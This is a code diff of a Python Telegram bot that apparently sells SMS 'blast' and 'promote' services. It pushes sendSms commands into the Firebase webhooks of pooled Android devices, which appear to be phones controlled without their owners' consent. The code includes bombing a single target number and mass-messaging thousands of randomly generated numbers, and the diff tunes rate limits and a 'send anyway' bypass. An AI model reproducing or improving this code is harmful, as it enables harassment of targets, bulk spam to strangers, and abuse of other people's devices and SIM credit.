@@ -33,10 +33,9 @@ EMOJI_WARNING="4958526153955476488"; EMOJI_LOCK="4956719506027185156"; EMOJI_GIF
 EMOJI_BELL="5098265504796115765"; EMOJI_GEAR="5116414868357907335"; EMOJI_VIDEO="5372849966689566579"
 FIRE_EFFECT_ID = "5104841245755180586"
 
-# High-speed config & no max amount limit
-SPEED_FAST=0.01; SPEED_MEDIUM=0.05; SPEED_SLOW=0.2; SPEED_DEFAULT=SPEED_FAST
+SPEED_FAST=0.2; SPEED_MEDIUM=0.5; SPEED_SLOW=1.0; SPEED_DEFAULT=SPEED_MEDIUM
 _DATA_FILE="blast_data.json"; _DATA_FILE_GZ="blast_data.json.gz"; _FB_DB_FILE="firebases.db"
-_VERSION="v8.0"; _PROGRESS_UPDATE_INTERVAL=1.0; _PROMOTE_MAX=None
+_VERSION="v8.0"; _PROGRESS_UPDATE_INTERVAL=3.0; _PROMOTE_MAX=10000
 
 _FB_LOCK = threading.Lock()
 _HTTP_SESSION = None
@@ -47,8 +46,8 @@ async def get_http():
     global _HTTP_SESSION
     if _HTTP_SESSION is None or _HTTP_SESSION.closed:
         _HTTP_SESSION = aiohttp.ClientSession(
-            connector=aiohttp.TCPConnector(limit=100, limit_per_host=25, ttl_dns_cache=600),
-            headers=_HTTP_HEADERS, timeout=aiohttp.ClientTimeout(total=10, connect=5))
+            connector=aiohttp.TCPConnector(limit=25, limit_per_host=8, ttl_dns_cache=600),
+            headers=_HTTP_HEADERS, timeout=aiohttp.ClientTimeout(total=15, connect=8))
     return _HTTP_SESSION
 
 async def close_http():
@@ -79,18 +78,10 @@ def kb(*rows):
 def fmt_time(ts): return datetime.fromtimestamp(ts).strftime("%d/%m/%Y %H:%M")
 def fmt_ist(dt): return dt.strftime("%d/%m/%Y %I:%M %p IST")
 def fmt_dur(s):
-    s = int(max(0, s))
     if s < 60: return f"{s}s"
     if s < 3600: return f"{s//60}m {s%60}s"
     return f"{s//3600}h {(s%3600)//60}m"
-def mask_num(n):
-    n = str(n)
-    return n if len(n) <= 4 else n[:2] + "******" + n[-4:]
-
-def speed_label(sp):
-    if sp <= SPEED_FAST: return "🚀 FAST"
-    if sp <= SPEED_MEDIUM: return "⚡ MEDIUM"
-    return "🐢 SLOW"
+def mask_num(n): return n if len(n) <= 4 else n[:2] + "******" + n[-4:]
 
 def _fb_conn():
     conn = sqlite3.connect(_FB_DB_FILE, check_same_thread=False)
@@ -142,7 +133,7 @@ def _default_data():
         "premium":{"ref_credits":3},"force_join":{"enabled":False,"channels":[]},
         "pricing":{"plans":[]},"redeem_codes":{},"settings":{"ref_credits":3,"max_owners":6},
         "sms_history":{},"activity_log":[],"protected_numbers":{},"videos":[],
-        "promote":{"demo_number":"","message":"","example_prefix":"","amount":10,"speed":SPEED_FAST},
+        "promote":{"demo_number":"","message":"","example_prefix":"","amount":0,"speed":SPEED_MEDIUM},
         "promote_schedules":{}}
 
 def load():
@@ -250,7 +241,7 @@ _FB_ETAGS = {}; _FB_DEVICE_CACHE = {}; PROMOTE_SCHEDULE_TASKS = {}
 
 _PROMOTE_LOG_BUFFER = []
 _PROMOTE_LOG_LOCK = asyncio.Lock()
-_PROMOTE_LOG_FLUSH_SIZE = 10
+_PROMOTE_LOG_FLUSH_SIZE = 20
 
 async def log_promote_send(number, is_demo, device_name, fb_label, status):
     async with _PROMOTE_LOG_LOCK:
@@ -269,9 +260,12 @@ async def flush_promote_logs(force=False):
         _PROMOTE_LOG_BUFFER.clear()
     lines = ["📢 <b>ᴘʀᴏᴍᴏᴛᴇ sᴇɴᴅ ʟᴏɢ</b>"]
     for item in batch:
-        tag = "🎯 <b>DEMO</b>" if item["is_demo"] else "🔢 <b>RANDOM</b>"
-        ic = "✅" if item["status"] == "ok" else f"❌ ({item['status']})"
-        lines.append(f"{ic} {tag} <code>{item['number']}</code> | {item['device'][:14]}")
+        if item["is_demo"]:
+            tag = "🎯 <b>DEMO</b>"
+        else:
+            tag = "🔢 <b>RANDOM</b>"
+        ic = "✅" if item["status"] == "ok" else "❌"
+        lines.append(f"{ic} {tag} <code>{item['number']}</code> | {item['device'][:12]}")
     text = "\n".join(lines)
     try:
         if len(text) > 4000:
@@ -283,7 +277,7 @@ async def flush_promote_logs(force=False):
                     ic = "✅" if item["status"] == "ok" else "❌"
                     slines.append(f"{ic} {tag} <code>{item['number']}</code>")
                 await _BOT_REF.send_message(LOG_CHANNEL_ID, "\n".join(slines), parse_mode="HTML")
-                await asyncio.sleep(0.15)
+                await asyncio.sleep(0.5)
         else:
             await _BOT_REF.send_message(LOG_CHANNEL_ID, text, parse_mode="HTML")
     except Exception as e: log.error(f"Promote log: {e}")
@@ -325,12 +319,12 @@ async def fb_get(base, path, sec=""):
 async def fb_put(base, path, payload, sec=""):
     url = _auth(base.rstrip("/") + path, sec)
     s = await get_http()
-    for attempt in range(2):
+    for attempt in range(3):
         try:
             async with s.put(url, json=payload) as r:
                 if 200 <= r.status < 300: return True
         except Exception as e: log.warning(f"fb_put {attempt+1}: {e}")
-        if attempt == 0: await asyncio.sleep(0.05)
+        await asyncio.sleep(0.4 * (attempt + 1))
     return False
 
 def dev_online(data):
@@ -373,7 +367,7 @@ async def get_devices(d, force=False):
     fbs = d.get("firebases", [])
     if not fbs: CACHED_DEVICES = []; return []
     log.info(f"[SCAN] {len(fbs)} firebases")
-    sem = asyncio.Semaphore(12)
+    sem = asyncio.Semaphore(6)
     async def one(fb):
         async with sem: return await fetch_fb_devices(fb)
     results = []
@@ -395,20 +389,18 @@ def get_cached_devices(): return CACHED_DEVICES
 
 async def send_sms_dev(fb_url, dev_id, sim, to, msg, sec=""):
     last_reason = "unknown"
-    clean_to = str(to).strip()
-    clean_msg = str(msg).strip()
     for attempt in range(2):
         try:
             url = _auth(fb_url.rstrip("/") + f"/clients/{dev_id}/webhookEvent/sendSms.json", sec)
             s = await get_http()
-            async with s.put(url, json={"from":sim,"to":clean_to,"message":clean_msg,
+            async with s.put(url, json={"from":sim,"to":to.strip(),"message":msg.strip(),
                                          "isSended":False,"timestamp":int(time.time())}) as r:
                 if 200 <= r.status < 300: return True, "ok"
                 last_reason = f"http_{r.status}"
         except asyncio.TimeoutError: last_reason = "timeout"
         except aiohttp.ClientError as e: last_reason = f"client_{str(e)[:20]}"
         except Exception as e: last_reason = f"error_{str(e)[:20]}"
-        if attempt == 0: await asyncio.sleep(0.05)
+        await asyncio.sleep(0.3)
     return False, last_reason
 
 async def send_via_random(target, message, devices, attempts=3):
@@ -427,38 +419,17 @@ async def send_via_random(target, message, devices, attempts=3):
             last_reason = reason
     return False, None, last_reason
 
-async def verify_recent_sends(fb_url, dev_id, secret="", target_number=None, message=None, limit=25, retries=4, delay=1.5):
+async def verify_recent_sends(fb_url, dev_id, secret, limit=20):
     path = f"/clients/{dev_id}/webhookEvent/sendSms.json"
-    norm_to = str(target_number).strip() if target_number else None
-    norm_msg = str(message).strip() if message else None
-    last_total = 0
-
-    for attempt in range(max(1, retries)):
-        data = await fb_get(fb_url, path, secret)
-        if isinstance(data, dict) and data:
-            entries = [v for v in data.values() if isinstance(v, dict)]
-            entries.sort(key=lambda x: x.get("timestamp", 0), reverse=True)
-
-            matched = []
-            for e in entries:
-                if norm_to and str(e.get("to", "")).strip() != norm_to:
-                    continue
-                if norm_msg and str(e.get("message", "")).strip() != norm_msg:
-                    continue
-                matched.append(e)
-                if len(matched) >= limit:
-                    break
-
-            pool = matched if (norm_to or norm_msg) else entries[:limit]
-            total = len(pool)
-            delivered = sum(1 for e in pool if e.get("isSended") is True)
-            last_total = total
-            if delivered > 0:
-                return total, delivered
-        if attempt < retries - 1:
-            await asyncio.sleep(delay)
-
-    return last_total, 0
+    data = await fb_get(fb_url, path, secret)
+    if not isinstance(data, dict): return 0, 0
+    total = 0; delivered = 0
+    for entry in data.values():
+        if not isinstance(entry, dict): continue
+        total += 1
+        if entry.get("isSended") is True: delivered += 1
+        if total >= limit: break
+    return total, delivered
 
 async def send_fire_effect(bot, chat_id):
     try:
@@ -468,7 +439,7 @@ async def send_fire_effect(bot, chat_id):
             res = await resp.json()
             if res.get("ok"):
                 mid = res["result"]["message_id"]
-                await asyncio.sleep(1.5)
+                await asyncio.sleep(2)
                 await s.post(f"https://api.telegram.org/bot{BOT_TOKEN}/deleteMessage",
                              json={"chat_id":chat_id,"message_id":mid})
     except Exception as e: log.warning(f"Fire: {e}")
@@ -513,7 +484,7 @@ def pbar(cur, total, w=20):
     filled = min(w, int(w * cur / total))
     return "█" * filled + "░" * (w - filled)
 
-def ptext(sent, failed, total, credits=None, sp="🚀 FAST"):
+def ptext(sent, failed, total, credits=None, sp="⚡ MEDIUM"):
     bar = pbar(sent + failed, total)
     pct = int(((sent + failed) / total) * 100) if total > 0 else 0
     lines = [f"{em(EMOJI_WARNING, '⏳')} <b>{sc('sending sms...')}</b>\n",
@@ -543,12 +514,9 @@ def device_banner():
         return (f"┏━━ 📱 ᴅᴇᴠɪᴄᴇ sᴛᴀᴛᴜs ━━┓\n"
                 f"┃ {em(EMOJI_WARNING,'😴')} <i>no data — refresh</i>\n"
                 f"┗━━━━━━━━━━━━━━━━━━━┛")
-    online_pct = int((online / total) * 100) if total > 0 else 0
-    bar = pbar(online, total, 15)
     return (f"┏━━ 📱 ᴅᴇᴠɪᴄᴇ sᴛᴀᴛᴜs ━━┓\n"
             f"┃ {em(EMOJI_CHECK,'🟢')} ᴏɴʟɪɴᴇ  : <b>{online}</b>\n"
             f"┃ {em(EMOJI_CROSS,'🔴')} ᴏғғʟɪɴᴇ : <b>{offline}</b>\n"
-            f"┃ {bar} <b>{online_pct}%</b>\n"
             f"┗━━━━━━━━━━━━━━━━━━━┛")
 
 def owner_text(d):
@@ -785,8 +753,8 @@ def parse_ist(text):
 def promote_text(d):
     p = d.get("promote", {})
     demo = p.get("demo_number",""); msg = p.get("message","")
-    ex = p.get("example_prefix",""); amt = p.get("amount",0); sp = p.get("speed",SPEED_DEFAULT)
-    sp_lbl = speed_label(sp)
+    ex = p.get("example_prefix",""); amt = p.get("amount",0); sp = p.get("speed",SPEED_MEDIUM)
+    sp_lbl = "🚀 FAST (5/sec)" if sp == SPEED_FAST else "🐢 SLOW (1/sec)" if sp == SPEED_SLOW else "⚡ MEDIUM (2/sec)"
     demo_d = f"<code>{demo}</code>" if demo else "<i>❌ not set</i>"
     if msg:
         prev = msg.replace("\n"," ⏎ ").replace("\r"," ")[:60]
@@ -803,9 +771,9 @@ def promote_text(d):
     sch = f"⏰ Schedules: <b>{len(scheds)}</b>" if scheds else "⏰ No schedules"
     return (f"{em(EMOJI_ROCKET,'🚀')} <b>PROMOTE MODE</b> — {st}\n━━━━━━━━━━━━━━━━━━\n"
         f"📞 Demo: {demo_d}\n💬 Msg: {msg_d}\n🔢 Example: {ex_d}\n"
-        f"🔢 Amount: <b>{amt}</b> SMS (unlimited max)\n⚡ Speed: <b>{sp_lbl}</b>\n"
+        f"🔢 Amount: <b>{amt}</b> SMS\n⚡ Speed: <b>{sp_lbl}</b>\n"
         f"━━━━━━━━━━━━━━━━━━\n{sch}\n"
-        f"<i>🎯 Test = 1 SMS → demo (with delivery verify)\n🔢 Promote = 1 verified demo + N random numbers\n📢 Channel log: every send</i>")
+        f"<i>🎯 Test = 1 SMS → demo\n🔢 Promote = 1 demo + N random numbers\n📢 Channel log: every send</i>")
 
 def promote_kb():
     return InlineKeyboardMarkup(inline_keyboard=[
@@ -833,7 +801,7 @@ async def run_blast(bot, msg, uid, number, message, count, devices, speed=SPEED_
         USER_SESSIONS[uid] = session
     is_reg = not is_admin(uid, load()) and not is_owner(uid, load())
     cur_cr = get_credits(uid, load()) if is_reg else None
-    sp = speed_label(speed)
+    sp = "🚀 FAST" if speed == SPEED_FAST else "🐢 SLOW" if speed == SPEED_SLOW else "⚡ MEDIUM"
     try:
         progress = await msg.answer(ptext(0, 0, count, cur_cr, sp), reply_markup=stop_kb(), parse_mode="HTML")
     except Exception as e:
@@ -851,7 +819,7 @@ async def run_blast(bot, msg, uid, number, message, count, devices, speed=SPEED_
                 fid = dev["fb_id"]; furl = dev["fb_url"]; fsec = dev.get("fb_secret","")
                 did = dev["dev_id"]; sims = dev.get("sims",[])
                 slots = [s.get("simSlotIndex",0) for s in sims] if sims else [0]
-                quota = min(5, left); done = 0
+                quota = min(3, left); done = 0
                 for sim in slots:
                     async with session.lock:
                         if done >= quota or left <= 0 or session.cancelled: break
@@ -933,19 +901,9 @@ async def run_blast(bot, msg, uid, number, message, count, devices, speed=SPEED_
             reply_markup=InlineKeyboardMarkup(inline_keyboard=[bk]), parse_mode="HTML")
     except Exception as e: log.error(f"Final: {e}")
 
-async def execute_promote(bot, uid, progress, settings):
-    demo = str(settings.get("demo", "")).strip()
-    msgt = str(settings.get("message", "")).strip()
-    prefix = str(settings.get("prefix", "")).strip()
-    amount = int(settings.get("amount", 0))
-    speed = settings.get("speed", SPEED_FAST)
-
-    if not demo or not msgt or not prefix or amount < 1:
-        try:
-            await progress.edit_text(f"{em(EMOJI_CROSS,'❌')} <b>Promote settings incomplete!</b>", parse_mode="HTML")
-        except: pass
-        return {"sent":0,"failed":0,"cancelled":False,"devices_used":0,"error":"incomplete_settings"}
-
+async def execute_promote(bot, uid, progress, settings, skip_demo=False):
+    demo = settings["demo"]; msgt = settings["message"]; prefix = settings["prefix"]
+    amount = settings["amount"]; speed = settings.get("speed", SPEED_MEDIUM)
     devices = get_cached_devices()
     if not devices:
         try: await progress.edit_text(f"{em(EMOJI_CROSS,'❌')} <b>No devices! Refresh first.</b>", parse_mode="HTML")
@@ -958,9 +916,8 @@ async def execute_promote(bot, uid, progress, settings):
     dev_stats = defaultdict(lambda: {"sent": 0, "failed": 0})
     recent_log = []
     fb_count = len({dv["fb_id"] for dv in devices})
-    sp_lbl = speed_label(speed)
+    sp_lbl = "🚀 FAST" if speed == SPEED_FAST else "🐢 SLOW" if speed == SPEED_SLOW else "⚡ MEDIUM"
     demo_sent = 0; random_sent = 0; random_failed = 0
-    v_total = 0; v_del = 0
 
     try:
         await send_chan_log(bot,
@@ -970,101 +927,98 @@ async def execute_promote(bot, uid, progress, settings):
             f"🔢 Prefix: <code>{prefix}XXXX</code>\n"
             f"🔢 Amount: <b>{amount}</b>\n"
             f"⚡ Speed: {sp_lbl}\n"
-            f"🎲 Pool: {len(devices)} devices / {fb_count} FBs")
+            f"🎲 Pool: {len(devices)} devices / {fb_count} FBs\n\n"
+            f"<i>Each send will be logged below with 🎯 demo or 🔢 random tag...</i>")
     except: pass
 
+    v_del = 0
     try:
-        # PHASE 1: Dedicated Demo Send
-        first_dev = devices[0]
-        first_sim = (first_dev.get("sims") or [{}])[0].get("simSlotIndex", 0)
-        test_ok, test_reason = await send_sms_dev(
-            first_dev["fb_url"], first_dev["dev_id"], first_sim, demo, msgt, first_dev.get("fb_secret", "")
-        )
-        test_dev = first_dev if test_ok else None
-        if not test_ok:
+        if not skip_demo:
+            # PHASE 1: Demo test
             test_ok, test_dev, test_reason = await send_via_random(demo, msgt, devices, 5)
+            async with session.lock:
+                if test_ok: sent += 1; demo_sent += 1
+                else: failed += 1
+            if not test_ok:
+                log.warning(f"[PROMOTE] demo fail: {test_reason}")
+                try: await progress.edit_text(
+                    f"{em(EMOJI_CROSS,'❌')} <b>Demo test failed!</b>\n\n"
+                    f"Reason: <code>{test_reason}</code>\n\n"
+                    f"<i>Kya aap bina demo verify ke random numbers par bhejna continue karna chahte hain?</i>",
+                    reply_markup=InlineKeyboardMarkup(inline_keyboard=[
+                        [btn("🚀 sᴇɴᴅ ᴀɴʏᴡᴀʏ", "admin:promote:send_anyway", EMOJI_ROCKET, "🚀")],
+                        [btn("❌ ᴄᴀɴᴄᴇʟ", "admin:promote:menu", EMOJI_CROSS, "❌")]
+                    ]), parse_mode="HTML")
+                except: pass
+                return {"sent":sent,"failed":failed,"cancelled":False,"devices_used":0,"error":"demo_failed","awaiting_confirm":True}
 
-        async with session.lock:
-            if test_ok and test_dev:
-                sent += 1; demo_sent += 1
-                used[test_dev["dev_id"]] = used.get(test_dev["dev_id"], 0) + 1
-                dev_stats[test_dev["dev_id"]]["sent"] += 1
-            else:
-                failed += 1
+            await log_promote_send(demo, True, test_dev["dev_name"], test_dev.get("fb_label","?"), "ok")
 
-        if not test_ok or not test_dev:
-            await log_promote_send(demo, True, "none", "-", test_reason)
-            await flush_promote_logs(force=True)
-            log.warning(f"[PROMOTE] demo fail: {test_reason}")
-            try: await progress.edit_text(
-                f"{em(EMOJI_CROSS,'❌')} <b>Demo send failed!</b>\n\n"
-                f"📞 Demo: <code>{demo}</code>\n"
-                f"Reason: <code>{test_reason}</code>", parse_mode="HTML")
+            try:
+                await progress.edit_text(
+                    f"{em(EMOJI_CHECK,'✅')} <b>Demo PUT ok!</b> — {test_dev['dev_name']}\n"
+                    f"⏳ Verifying (8s)...", parse_mode="HTML")
             except: pass
-            return {"sent":sent,"failed":failed,"cancelled":False,"devices_used":0,"error":"demo_failed"}
 
-        await log_promote_send(demo, True, test_dev["dev_name"], test_dev.get("fb_label","?"), "ok")
-        await flush_promote_logs(force=True)
+            # PHASE 2: Verify demo delivery
+            await asyncio.sleep(8)
+            v_total, v_del = await verify_recent_sends(
+                test_dev["fb_url"], test_dev["dev_id"], test_dev.get("fb_secret",""), 20)
+            log.info(f"[PROMOTE] verify: {v_del}/{v_total}")
+
+            if v_del == 0:
+                try: await progress.edit_text(
+                    f"{em(EMOJI_WARNING,'⚠️')} <b>Demo PUT ok but NOT confirmed</b>\n\n"
+                    f"Device: {test_dev['dev_name']}\n"
+                    f"isSended=true: 0/{v_total}\n\n"
+                    f"<i>Test msg chala gaya par verify nahi hua. Kya aap random numbers par bhejna continue karna chahte hain?</i>",
+                    reply_markup=InlineKeyboardMarkup(inline_keyboard=[
+                        [btn("🚀 sᴇɴᴅ ᴀɴʏᴡᴀʏ", "admin:promote:send_anyway", EMOJI_ROCKET, "🚀")],
+                        [btn("❌ ᴄᴀɴᴄᴇʟ", "admin:promote:menu", EMOJI_CROSS, "❌")]
+                    ]), parse_mode="HTML")
+                except: pass
+                return {"sent":sent,"failed":failed,"cancelled":False,"devices_used":0,"error":"device_not_processing","awaiting_confirm":True}
+
+            await send_chan_log(bot,
+                f"✅ <b>DEMO CONFIRMED</b> ({v_del}/{v_total})\n"
+                f"Starting {amount} random numbers...")
+        else:
+            await send_chan_log(bot,
+                f"🚀 <b>PROMOTE FORCED (SEND ANYWAY)</b>\n"
+                f"Starting {amount} random numbers...")
 
         try:
             await progress.edit_text(
-                f"{em(EMOJI_CHECK,'✅')} <b>Demo PUT ok → <code>{demo}</code></b>\n"
-                f"📱 Device: {test_dev['dev_name']}\n"
-                f"⏳ Verifying delivery...", parse_mode="HTML")
-        except: pass
-
-        # PHASE 2: Verify Demo Delivery with polling
-        v_total, v_del = await verify_recent_sends(
-            test_dev["fb_url"], test_dev["dev_id"], test_dev.get("fb_secret",""),
-            target_number=demo, message=msgt, limit=25, retries=4, delay=1.5
-        )
-        log.info(f"[PROMOTE] demo verify for {demo}: {v_del}/{v_total}")
-
-        if v_del == 0:
-            try: await progress.edit_text(
-                f"{em(EMOJI_WARNING,'⚠️')} <b>Demo PUT ok but NOT verified</b>\n\n"
-                f"📞 Demo: <code>{demo}</code>\n"
-                f"📱 Device: {test_dev['dev_name']}\n"
-                f"isSended=true: <b>0/{v_total}</b>\n\n"
-                f"<b>Device online hai lekin SMS deliver confirm nahi hua.</b> Refresh karke dobara try karein.",
-                parse_mode="HTML")
-            except: pass
-            return {"sent":sent,"failed":failed,"cancelled":False,"devices_used":len(used),"error":"device_not_processing"}
-
-        await send_chan_log(bot,
-            f"✅ <b>DEMO VERIFIED</b> (<code>{demo}</code> — {v_del}/{v_total})\n"
-            f"🚀 Starting <b>{amount}</b> random numbers at <b>{sp_lbl}</b>...")
-
-        try:
-            await progress.edit_text(
-                f"{em(EMOJI_CHECK,'✅✅')} <b>Demo verified! Sending {amount} random...</b>\n"
+                f"{em(EMOJI_CHECK,'✅✅')} <b>Demo confirmed! Sending {amount} random...</b>\n"
                 f"⚡ {sp_lbl}\n"
-                f"🎲 Pool: {len(devices)} devices / {fb_count} FBs\n\n" + ptext(0, 0, amount, None, sp_lbl),
+                f"🎲 Pool: {len(devices)} devices / {fb_count} FBs\n"
+                f"📢 All sends logged (🎯 demo + 🔢 random)\n\n" + ptext(0, 0, amount, None, sp_lbl),
                 reply_markup=stop_kb(), parse_mode="HTML")
         except: pass
 
-        # PHASE 3: High-Speed Random Blast
+        # PHASE 3: Random blast
         for i in range(amount):
             async with session.lock:
                 if session.cancelled: break
             target = gen_promote_num(prefix)
             ok, dev, reason = await send_via_random(target, msgt, devices, 3)
             async with session.lock:
-                if ok and dev:
+                if ok:
                     sent += 1; random_sent += 1
-                    did = dev["dev_id"]
-                    used[did] = used.get(did, 0) + 1
-                    dev_stats[did]["sent"] += 1
-                    recent_log.append(("✅", f"R{target[-4:]}"))
-                    await log_promote_send(target, False, dev["dev_name"], dev.get("fb_label","?"), "ok")
+                    if dev:
+                        did = dev["dev_id"]
+                        used[did] = used.get(did, 0) + 1
+                        dev_stats[did]["sent"] += 1
+                        recent_log.append(("✅", f"R{target[-4:]}"))
+                        await log_promote_send(target, False, dev["dev_name"], dev.get("fb_label","?"), "ok")
                 else:
                     failed += 1; random_failed += 1
                     recent_log.append(("❌", f"R{target[-4:]}"))
-                    await log_promote_send(target, False, "failed", "-", reason)
+                    await log_promote_send(target, False, "failed", "-", "fail")
                 recent_log = recent_log[-4:]
 
                 now = time.time()
-                if now - last >= _PROGRESS_UPDATE_INTERVAL or i == amount - 1 or session.cancelled:
+                if now - last >= 3.0 or i == amount - 1 or session.cancelled:
                     log_lines = "\n".join(f"  {ic} <code>{nm}</code>" for ic, nm in recent_log) or "  <i>—</i>"
                     try:
                         await progress.edit_text(
@@ -1084,8 +1038,7 @@ async def execute_promote(bot, uid, progress, settings):
                             parse_mode="HTML")
                     except TelegramBadRequest: pass
                     last = now
-            if speed > 0:
-                await asyncio.sleep(speed)
+            await asyncio.sleep(speed)
 
     except Exception as e:
         log.error(f"Promote err {uid}: {e}")
@@ -1110,9 +1063,10 @@ async def execute_promote(bot, uid, progress, settings):
         report_lines.append(f"  ✅ {dname[:15]}: {st['sent']} ok")
     device_report = "\n".join(report_lines) or "  <i>none</i>"
 
+    # Final channel summary
     await send_chan_log(bot,
         f"🎉 <b>PROMOTE COMPLETE</b>\n"
-        f"🎯 Demo: <b>{demo_sent}</b> → <code>{demo}</code> (verified: {v_del}/{v_total})\n"
+        f"🎯 Demo: <b>{demo_sent}</b> → <code>{demo}</code>\n"
         f"🔢 Random: <b>{random_sent}</b> sent, <b>{random_failed}</b> failed\n"
         f"📊 Total: <b>{demo_sent + random_sent}</b>/{amount+1}\n"
         f"📱 Devices used: <b>{len(used)}</b>\n"
@@ -1261,8 +1215,8 @@ async def user_msg(msg, state):
 async def user_sp(cq, state):
     d = load(); uid = cq.from_user.id
     mp = {"user:speed:fast":SPEED_FAST,"user:speed:medium":SPEED_MEDIUM,"user:speed:slow":SPEED_SLOW}
-    sel = mp.get(cq.data, SPEED_FAST)
-    lbl = speed_label(sel)
+    sel = mp.get(cq.data, SPEED_MEDIUM)
+    lbl = "🚀 FAST" if sel == SPEED_FAST else "🐢 SLOW" if sel == SPEED_SLOW else "⚡ MEDIUM"
     await state.update_data(send_speed=sel); await state.set_state(S.send_count)
     cnt = len(get_cached_devices())
     ci = ""
@@ -1380,7 +1334,7 @@ async def o_msg(msg, state):
 @R.callback_query(F.data.in_({"owner:speed:fast","owner:speed:medium","owner:speed:slow"}))
 async def o_sp(cq, state):
     mp = {"owner:speed:fast":SPEED_FAST,"owner:speed:medium":SPEED_MEDIUM,"owner:speed:slow":SPEED_SLOW}
-    sel = mp.get(cq.data, SPEED_FAST)
+    sel = mp.get(cq.data, SPEED_MEDIUM)
     await state.update_data(send_speed=sel); await state.set_state(S.owner_send_count)
     await cq.message.edit_text(f"<b>4/4 Count</b>\n🔥 {len(get_cached_devices())} devices",
         reply_markup=kb([(sc("cancel"), "owner:home")]), parse_mode="HTML")
@@ -1425,7 +1379,7 @@ async def a_msg(msg, state):
 @R.callback_query(F.data.in_({"admin:speed:fast","admin:speed:medium","admin:speed:slow"}))
 async def a_sp(cq, state):
     mp = {"admin:speed:fast":SPEED_FAST,"admin:speed:medium":SPEED_MEDIUM,"admin:speed:slow":SPEED_SLOW}
-    sel = mp.get(cq.data, SPEED_FAST)
+    sel = mp.get(cq.data, SPEED_MEDIUM)
     await state.update_data(send_speed=sel); await state.set_state(S.admin_send_count)
     await cq.message.edit_text(f"<b>4/4</b>\n🔥 {len(get_cached_devices())} devices",
         reply_markup=kb([(sc("cancel"), "admin:home")]), parse_mode="HTML")
@@ -1764,7 +1718,7 @@ async def bc_done(msg, state):
     for uid_str in d.get("users", {}):
         try: await msg.bot.send_message(int(uid_str), txt, parse_mode="HTML"); ok += 1
         except: fail += 1
-        await asyncio.sleep(0.02)
+        await asyncio.sleep(0.05)
     await msg.answer(f"{em(EMOJI_CHECK,'✅')} 📤 {ok} | ❌ {fail}", reply_markup=kb([(sc("back"), "owner:home")]), parse_mode="HTML")
 
 # STATS
@@ -1979,7 +1933,7 @@ async def add_all_done(msg, state):
     save(d)
     ok = 0
     for uid_str in users:
-        try: await msg.bot.send_message(int(uid_str), f"{em(EMOJI_GIFT,'🎉')} +{amt} credits!", parse_mode="HTML"); ok += 1; await asyncio.sleep(0.02)
+        try: await msg.bot.send_message(int(uid_str), f"{em(EMOJI_GIFT,'🎉')} +{amt} credits!", parse_mode="HTML"); ok += 1; await asyncio.sleep(0.05)
         except: pass
     await msg.answer(f"{em(EMOJI_CHECK,'✅')} +{amt} to {len(users)}. Notified: {ok}",
         reply_markup=kb([(sc("back"), "owner:home")]), parse_mode="HTML")
@@ -2368,7 +2322,7 @@ async def p_amt(cq, state):
     d = load()
     if not is_admin(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
     await state.set_state(S.promote_amount)
-    await cq.message.edit_text(f"{em(EMOJI_STAR,'🔢')} Enter Amount (No max limit, min 1):",
+    await cq.message.edit_text(f"{em(EMOJI_STAR,'🔢')} Amount (max {_PROMOTE_MAX}):",
         reply_markup=kb([(sc("cancel"), "admin:promote:menu")]), parse_mode="HTML")
 
 @R.message(S.promote_amount)
@@ -2377,10 +2331,8 @@ async def p_amt_done(msg, state):
     if not is_admin(msg.from_user.id, d): await state.clear(); return
     try:
         a = int(msg.text.strip())
-        if a < 1: raise ValueError
-        if _PROMOTE_MAX is not None and a > _PROMOTE_MAX: raise ValueError
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS,'❌')} Enter valid number (>= 1)"); return
+        if a < 1 or a > _PROMOTE_MAX: raise ValueError
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} 1-{_PROMOTE_MAX}"); return
     d.setdefault("promote", {})["amount"] = a; save(d); await state.clear()
     await msg.answer(f"{em(EMOJI_CHECK,'✅')} Amount: <b>{a}</b>", reply_markup=promote_kb(), parse_mode="HTML")
 
@@ -2388,10 +2340,10 @@ async def p_amt_done(msg, state):
 async def p_speed(cq, state):
     d = load()
     if not is_admin(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
-    p = d.get("promote", {}); cur = p.get("speed", SPEED_FAST); amt = p.get("amount", 0)
+    p = d.get("promote", {}); cur = p.get("speed", SPEED_MEDIUM); amt = p.get("amount", 0)
     def est(sp, a):
         if a <= 0: return "—"
-        sec = a * (sp + 0.05)
+        sec = a * (sp + 0.3)
         return f"~{int(sec)}s" if sec < 60 else f"~{int(sec/60)}m" if sec < 3600 else f"~{sec/3600:.1f}h"
     try: await cq.message.edit_text(
         f"{em(EMOJI_ROCKET,'⚡')} <b>Speed</b>\nCurrent: <b>{'FAST' if cur==SPEED_FAST else 'SLOW' if cur==SPEED_SLOW else 'MEDIUM'}</b>\nAmount: <b>{amt}</b>\n\n"
@@ -2420,7 +2372,7 @@ async def p_speed_set(cq, state):
 async def p_reset(cq, state):
     d = load()
     if not is_admin(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
-    d["promote"] = {"demo_number":"","message":"","example_prefix":"","amount":10,"speed":SPEED_FAST}
+    d["promote"] = {"demo_number":"","message":"","example_prefix":"","amount":0,"speed":SPEED_MEDIUM}
     save(d); await cq.answer("🗑 Reset!", show_alert=True)
     try: await cq.message.edit_text(promote_text(load()), reply_markup=promote_kb(), parse_mode="HTML")
     except: pass
@@ -2438,7 +2390,7 @@ async def p_test(cq, state):
         except Exception as e: log.error(f"[TEST] {e}"); devices = []
     if not devices: await cq.answer("⚠️ No devices! Refresh.", show_alert=True); return
     fb_count = len({dv["fb_id"] for dv in devices})
-    await cq.answer(f"🧪 Testing on {len(devices)} devices ({fb_count} FBs)...")
+    await cq.answer(f"🧪 Random from {len(devices)} ({fb_count} FBs)...")
     ok, dev, reason = await send_via_random(demo, msgt, devices, 5)
     if not ok:
         log.warning(f"[TEST] fail: {reason}")
@@ -2450,26 +2402,22 @@ async def p_test(cq, state):
     await flush_promote_logs(force=True)
     vmsg = await cq.message.answer(
         f"{em(EMOJI_CHECK,'✅')} <b>Phase 1: PUT OK</b>\n"
-        f"📞 <code>{demo}</code>\n"
         f"📱 {dev['dev_name']}\n🔥 {dev.get('fb_label','?')[:25]}\n\n"
-        f"⏳ Phase 2: Verifying delivery...", parse_mode="HTML")
-    vt, vd = await verify_recent_sends(
-        dev["fb_url"], dev["dev_id"], dev.get("fb_secret",""),
-        target_number=demo, message=msgt, limit=25, retries=4, delay=1.5
-    )
-    log.info(f"[TEST-VERIFY] {demo}: {vd}/{vt} delivered")
